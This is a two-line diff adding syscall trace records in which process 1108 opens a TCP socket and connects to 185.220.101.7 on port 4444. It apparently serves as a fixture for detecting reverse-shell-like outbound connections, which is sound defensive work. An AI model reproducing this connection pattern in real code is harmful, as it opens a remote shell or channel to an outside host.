@@ -1,0 +1,2 @@
+1108  1700000800.100000 socket(AF_INET, SOCK_STREAM, IPPROTO_IP) = 3
+1108  1700000800.200000 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("185.220.101.7")}, 16) = 0
